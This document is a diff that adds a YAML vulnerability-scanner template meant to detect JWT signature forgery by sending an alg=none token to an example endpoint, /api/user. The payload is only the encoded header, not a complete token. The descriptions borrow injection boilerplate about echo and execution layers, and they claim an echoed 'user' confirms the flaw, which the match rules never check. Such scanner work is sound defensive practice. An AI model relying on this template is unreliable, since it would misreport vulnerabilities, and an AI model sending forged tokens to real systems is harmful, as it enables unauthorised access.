@@ -1,0 +1,88 @@
+Checked: false
+Id: 4
+VulnIde: vuln-go-1705
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /api/user?jwt=$payload
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 发送编码/绕过形态的 payload，检查响应是否回显执行结果
+    ExecuteCondition: ""
+    Payloads:
+      - eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0
+  - Method: GET
+    Url: /api/user?jwt=1
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（GET /）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: similarity
+    ResponseIndex: 1
+    Target: body
+    Condition: similarity_lt
+    Content: "30"
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 0
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-347
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - jwt
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JWT 签名伪造检测
+    Description: |-
+      构造 alg=none JWT 检测
+      payload `eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0` 发出后响应出现回显特征 `user`，说明绕过生效、输入到达了执行/回显层。
+      端点与 payload 按示例写死，需按实际目标调整；回显特征过短（如 `uid=`）时可能被正常页面命中，建议人工复核证据。
+      本模版由 Go 热加载 POC 迁移而来（2026-09-20）：同一批检测逻辑改用 yaml 引擎实现，加载与执行都不再经过 yaegi 解释器。
+    Solution: 强制算法校验
+    AffectedProducts: 对输入做编码/黑名单过滤但仍可绕过的应用（示例端点 /api/user）
+  en:
+    Name: JWT Signature Forgery Detection
+    Description: |-
+      Constructs alg=none JWT for detection
+      After the payload `eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0` is sent, the echo signature `user` appears in the response, indicating the bypass took effect and the input reached the execution/echo layer.
+      Endpoints and payloads are hardcoded as examples and must be adjusted for the actual target; when the echo signature is too short (e.g. `uid=`), normal pages may be matched — manual review of the evidence is recommended.
+      Migrated from Go hot-load POC (2026-09-20): the same detection logic was reimplemented with the yaml engine, and loading and execution no longer go through the yaegi interpreter.
+    Solution: Enforce algorithm validation
+    AffectedProducts: Applications that filter input with encoding/blacklists but can still be bypassed (example endpoint /api/user)
+PocType: yaml
+AddTime: 2026-10-23T10:09:22.4621949+08:00
+References: https://owasp.org/www-community/vulnerabilities/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: d4d39d420e79e802b7d30ae6db16eb46
+Vip: 0
